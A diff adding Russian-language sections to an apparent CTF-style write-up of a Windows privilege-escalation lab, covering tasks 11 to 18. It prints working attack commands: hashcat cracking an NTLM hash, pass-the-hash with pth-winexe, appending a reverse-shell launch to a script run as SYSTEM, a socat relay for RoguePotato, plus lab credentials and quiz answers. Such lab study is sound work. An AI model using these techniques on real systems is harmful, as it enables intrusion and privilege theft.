@@ -189,6 +189,95 @@ rdesktop -u user -p password321 10.10.6.243
 <img width="541" height="53" alt="1" src="https://github.com/user-attachments/assets/16a7d2a2-c54f-4180-b611-2a573304aa08" />
 <img width="729" height="303" alt="1" src="https://github.com/user-attachments/assets/29656767-0549-45a3-a64f-6db1c6a8c2c3" />
 
+Читаю хэши и ввожу требуемый хэш для ответа на вопрос 11 задания
+
+<img width="761" height="151" alt="1" src="https://github.com/user-attachments/assets/2ebf5e51-0fb9-4075-8ff8-948260cbadf7" />
+
+С помощью  hashcat -m 1000 --force a9fdfa038c4b75ebc76dc855dd74f0da /usr/share/wordlists/rockyou.txt расшифровываю хэш admin
+
+<img width="435" height="132" alt="1" src="https://github.com/user-attachments/assets/d5b047b1-0a03-4ffb-8b85-652f3521a80c" />
+
+Задание 12 
+
+Требуется зайти от имени администрантора использую не взломанный хэш
+pth-winexe -U 'admin%aad3b435b51404eeaad3b435b51404ee:a9fdfa038c4b75ebc76dc855dd74f0da' //10.10.195.87 cmd.exe
+
+<img width="985" height="145" alt="1" src="https://github.com/user-attachments/assets/0f9114fe-7a95-4183-9981-940ccdeb4daf" />
+
+Задание 13
+
+Посмотреть содержимое скрипта C:\DevTools\CleanUp.ps1 script
+
+<img width="662" height="151" alt="1" src="https://github.com/user-attachments/assets/d6017d1f-0128-4a62-9dcc-c118863b2add" />
+
+Похоже, скрипт запускается от имени SYSTEM каждую минуту. Используя accesschk.exe, вспоминаю, что у меня есть возможность записи в этот файл:
+
+<img width="794" height="292" alt="1" src="https://github.com/user-attachments/assets/0190f30d-2816-4bc9-b2de-42beb36a8801" />
+
+Добавляю в этот скрипт строку с запуском реверс шелла, запускаю слушатель и жду минуту
+
+echo C:\PrivEsc\reverse.exe >> C:\DevTools\CleanUp.ps1
+
+<img width="594" height="146" alt="1" src="https://github.com/user-attachments/assets/54fb8ef4-54fb-4c39-a7ae-948af59856c0" />
+
+Задание 14
+
+С помощью команды rdesktop -u user -p password321 10.10.195.87 захожу на машину от имени пользователя
+Захожу на рабочем столе в приложение AdminPain
+Запускаю терминал и проверяю с какими правами запускается этот приложение с помощью команды tasklist /V | findstr mspaint.exe
+
+<img width="981" height="78" alt="1" src="https://github.com/user-attachments/assets/fd77e145-df3c-4c2d-ac70-f713aab6ed06" />
+
+Вижу, что приложение запускается с правами администратора
+Захожу в приложение, Открыть файл, в строке поиска забиваю file://c:/windows/system32/cmd.exe, захожу под именем SYSTEM
+
+<img width="1009" height="386" alt="1" src="https://github.com/user-attachments/assets/f1a9da69-bb8f-4e14-9d44-dae6d29168fc" />
+
+Задание 15
+
+Используя accesschk.exe, обращаю внимание, что группа BUILTIN\Users может записывать файлы в каталог StartUp:
+C:\PrivEsc\accesschk.exe /accepteula -d "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp"
+
+<img width="942" height="330" alt="1" src="https://github.com/user-attachments/assets/507e87e2-e290-4d76-a7fc-83a26041f60a" />
+
+Используя cscript, запускаю скрипт C:\PrivEsc\CreateShortcut.vbs, который должен создать новый ярлык для исполняемого файла reverse.exe в каталоге автозагрузки:
+
+Используя команду rdesktop -u admin 10.10.7.92 имитирую вход от имени администратора
+
+<img width="1175" height="687" alt="1" src="https://github.com/user-attachments/assets/d3b39d0d-ab30-4d58-a1c5-c9caa9cf8a46" />
+
+Задание 16.
+
+Настройте перенаправление socat в Kali, перенаправив порт Kali 135 на порт 9999 в Windows:
+
+sudo socat tcp-listen:135,reuseaddr,fork tcp:10.10.7.92:9999
+
+Запускаю прослушиватель в Kali. Сымитирую получение оболочки учётной записи службы, войдя в RDP как администратор, запустив командную строку с повышенными привилегиями (щёлкните правой кнопкой мыши и выберите «Запустить от имени администратора») и используя PSExec64.exe для запуска исполняемого файла reverse.exe, созданного мною с правами учётной записи «локальная служба»:
+
+<img width="607" height="98" alt="1" src="https://github.com/user-attachments/assets/7a7f85c5-5d4f-407c-a185-c3aba64edfe0" />
+
+Запускаю слушатель на Kali
+Теперь в обратной оболочке «локальной службы», которую я вызвал, запускаю эксплойт RoguePotato, чтобы вызвать вторую обратную оболочку, работающую с привилегиями SYSTEM (соответственно обновится IP-адрес на IP-адрес моего Kali):
+
+Вопрос 1 Назовите одну привилегию пользователя, которая позволяет этому эксплойту работать.
+Ответ SeImpersonatePrivilege
+Вопрос 2 Назовите другую привилегию пользователя, которая позволяет этому эксплойту работать.
+Ответ SeAssignPrimaryTokenPrivilege
+
+Задание 17
+
+Эта задача примерно такая же, как и задача 16, поэтому я не буду вдаваться в подробности.
+
+Запустил прослушиватель в Kali. Сымитировал получение оболочки учётной записи службы, войдя в RDP как администратор, запустив командную строку с повышенными привилегиями (щёлкнул правой кнопкой мыши и выберал «Запустить от имени администратора») и используя PSExec64.exe для запуска исполняемого файла reverse.exe, созданного мною с правами учётной записи «локальная служба»
+
+Задание 18 
+Разработано несколько инструментов, помогающих обнаружить потенциальное повышение привилегий в Windows. Четыре из них включены в виртуальную машину Windows в каталоге C:\PrivEsc:
+<img width="1310" height="593" alt="1" src="https://github.com/user-attachments/assets/a2da0316-181a-40b6-8a15-6bbd08cfb8fd" />
+
+
+
+
+
 
 
 
